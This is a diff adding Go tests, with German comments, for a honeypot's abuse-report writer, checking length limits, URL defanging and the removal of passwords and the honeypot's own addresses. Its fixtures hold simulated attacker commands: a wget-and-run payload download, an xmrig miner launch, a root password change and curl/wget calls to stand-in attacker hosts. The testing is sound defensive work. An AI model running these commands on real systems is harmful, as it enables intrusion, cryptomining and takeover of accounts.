@@ -3,6 +3,7 @@ package main
 import (
 	"context"
 	"encoding/json"
+	"fmt"
 	"net/http"
 	"net/http/httptest"
 	"slices"
@@ -234,5 +235,62 @@ func TestAbuseReportRound(t *testing.T) {
 	mu.Unlock()
 	if sent != 1 || !time.Now().Add(30*time.Minute).Before(h.abuse.pauseUntil) {
 		t.Fatalf("401: %d Aufrufe (erwartet 1), Pause bis %v", sent, h.abuse.pauseUntil)
+	}
+}
+
+// Ausführlicher Bericht: Zeitraum, Befehle, entschärfte Adressen, keine Passwörter, höchstens 1.000 Zeichen.
+func TestAbuseCommentDetails(t *testing.T) {
+	evs := sshBrute("203.0.113.50")
+	evs = append(evs,
+		svcCmd("ssh", "uname -a"),
+		svcCmd("ssh", "echo 'root:geheim123' | chpasswd"),
+		svcCmd("ssh", "cd /tmp; wget http://malware.example/bins/x86; chmod +x x86; ./x86"),
+		svcCmd("ssh", "nohup ./xmrig -o pool.example:3333 &"))
+	a := attackOf(evs...)
+	c := abuseComment(a, []string{"nas-backup01"})
+	t.Log(c)
+	if len(c) > 1000 {
+		t.Fatalf("zu lang: %d", len(c))
+	}
+	for _, want := range []string{"Honeypot (SSH)", "UTC", "login attempts", "users root", "commands: uname -a", "hxxp://malware[.]example"} {
+		if !strings.Contains(c, want) {
+			t.Errorf("fehlt %q: %s", want, c)
+		}
+	}
+	for _, bad := range []string{"geheim123", "http://malware.example"} {
+		if strings.Contains(c, bad) {
+			t.Errorf("enthält %q: %s", bad, c)
+		}
+	}
+	// Viel Inhalt: Es bleibt bei 1.000 Zeichen, und der Kopf steht vorn
+	for i := 0; i < 40; i++ {
+		evs = append(evs, svcCmd("ssh", fmt.Sprintf("cat /etc/passwd%d | grep root%s", i, strings.Repeat("x", 60))))
+	}
+	c = abuseComment(attackOf(evs...), nil)
+	if len(c) > 1000 || !strings.HasPrefix(c, "Honeypot (SSH): ") {
+		t.Fatalf("lang: %d %q", len(c), c[:min(80, len(c))])
+	}
+}
+
+// Audit: Kürzen erst nach dem Säubern, häufige Passwörter zerstören den Bericht nicht, Umlaut-Passwörter
+// und Großschreibung, Zugangsdaten in Adressen und Domains ohne Schema werden behandelt.
+func TestAbuseCommentAuditFaelle(t *testing.T) {
+	rr := loginEv("ssh", "root", "root", nil)
+	um := loginEv("ssh", "admin", "Passwört1", nil)
+	lang := strings.Repeat("a", 70)
+	evs := []*Event{rr, um,
+		svcCmd("ssh", "echo Passwört1 > /tmp/p"),
+		svcCmd("ssh", "cd /tmp; "+lang+"; wget http://203.0.113.77/x"),
+		svcCmd("ssh", "curl HtTp://u:geheimx@evil.example:8080/a; wget evil2.example/x.sh"),
+	}
+	c := abuseComment(attackOf(evs...), []string{"honeypot-berlin.example.org", "203.0.113.77"})
+	t.Log(c)
+	for _, bad := range []string{"Passwört1", "Passwoert1", "203.0", "203[.]0", "geheimx", "HtTp", "evil.example", "evil2.example", "[password], [password]"} {
+		if strings.Contains(c, bad) {
+			t.Errorf("enthält %q", bad)
+		}
+	}
+	if !strings.Contains(c, "root") || !strings.Contains(c, "users admin") || !strings.Contains(c, "evil2[.]example/x.sh") {
+		t.Errorf("Benutzer oder entschärfte Domain fehlen: %s", c)
 	}
 }
